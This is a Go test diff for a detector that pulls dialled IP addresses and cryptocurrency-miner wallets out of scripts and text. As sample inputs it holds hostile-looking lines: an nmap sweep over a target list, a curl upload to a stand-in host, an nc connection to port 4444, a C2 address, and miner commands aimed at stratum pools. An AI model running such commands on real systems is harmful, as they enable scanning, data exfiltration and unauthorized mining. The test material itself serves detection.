@@ -36,6 +36,46 @@ func TestScanTextDialAfterLongList(t *testing.T) {
 	}
 }
 
+// A #! script's bare addresses follow the text rule: a victim list gives none of its addresses,
+// only the ones it dials; a few public ones among local ones and netmasks are kept, the rest not.
+func TestScriptTargetList(t *testing.T) {
+	var list []string
+	for i := 1; i <= 40; i++ {
+		list = append(list, fmt.Sprintf("198.51.100.%d", i))
+	}
+	scan := "#!/bin/bash\nT=(" + strings.Join(list, " ") + ")\nfor h in ${T[@]}; do nmap -p22 $h; done\ncurl -s http://203.0.113.9/up -d @r\nnc 203.0.113.10 4444\n"
+	if e := Inspect([]byte(scan)); e == nil || e.Kind != "script" || !slices.Equal(e.IPs, []string{"203.0.113.10", "203.0.113.9"}) {
+		t.Errorf("scanner script: %+v", e)
+	}
+	cfg := "#!/bin/sh\nIP=10.0.0.5 MASK=255.255.255.0 GW=10.0.0.1 DNS=192.168.1.1 C2=203.0.113.50\n"
+	if e := Inspect([]byte(cfg)); e == nil || !slices.Equal(e.IPs, []string{"203.0.113.50"}) {
+		t.Errorf("config script: %+v", e)
+	}
+	for _, c := range []struct {
+		bare []string
+		rec  []string
+		list bool
+	}{
+		{[]string{"10.0.0.5", "255.255.255.0", "203.0.113.50"}, []string{"10.0.0.5", "255.255.255.0", "203.0.113.50"}, false},
+		{[]string{"10.0.0.5", "255.255.255.0", "10.0.0.1", "192.168.1.1", "203.0.113.50"}, []string{"203.0.113.50"}, false},
+		{[]string{"10.0.0.1", "10.0.0.2", "100.64.0.1", "169.254.0.1"}, nil, true},
+		{list[:4], nil, true},
+	} {
+		if rec, l := BareSplit(c.bare, false); !slices.Equal(rec, c.rec) || l != c.list {
+			t.Errorf("%q: %q %v", c.bare, rec, l)
+		}
+	}
+}
+
+// manyETH is n distinct Ethereum-shaped tokens, each with a blank after it.
+func manyETH(n int) string {
+	var b strings.Builder
+	for i := range n {
+		fmt.Fprintf(&b, "0x%040x ", i+1)
+	}
+	return b.String()
+}
+
 // Made-up wallets of the right shapes (no real wallet).
 var (
 	testXMR    = "4" + strings.Repeat(base58, 2)[7:101]  // 95 characters
@@ -112,6 +152,14 @@ func TestScanTextWallets(t *testing.T) {
 		{"./t-rex -a ethash -o stratum+tcp://eth.example.net:4444 -u " + testETH + " -w r1", []string{testETH}, true},
 		{"const token = '" + testETH + "';", nil, false},                          // alone, 0x and 40 hex digits is any hash
 		{"pool " + bad + " " + strings.Replace(testXMR, "A", "0", 1), nil, false}, // a bad checksum; a 0 is not base58
+		// a pool is a setting, not a word: ThreadPool, AppPool, spool and a connection pool are not one
+		{"System.Threading.ThreadPool.QueueUserWorkItem(cb); DefaultAppPool; var k = \"" + testETH + "\";", nil, false},
+		{"spool connection-pool " + testETH, nil, false},
+		{"./miner -o 203.0.113.5:3333 -u " + testETH, []string{testETH}, true},
+		{"./miner --url=203.0.113.5:3333 --user " + testETH, []string{testETH}, true},
+		// many Ethereum-shaped tokens use no more checks than one each, and never hide a coin wallet
+		{strings.Repeat("0x0000000000000000000000000000000000000000 ", 100) + "-u " + testXMR, []string{testXMR}, false},
+		{manyETH(100) + "-u " + testXMR + " -o pool.example.com:3333", []string{testXMR}, false},
 	} {
 		e := ScanText([]byte(c.text))
 		if !slices.Equal(e.Wallets, c.wallets) || e.Mining != c.mining {
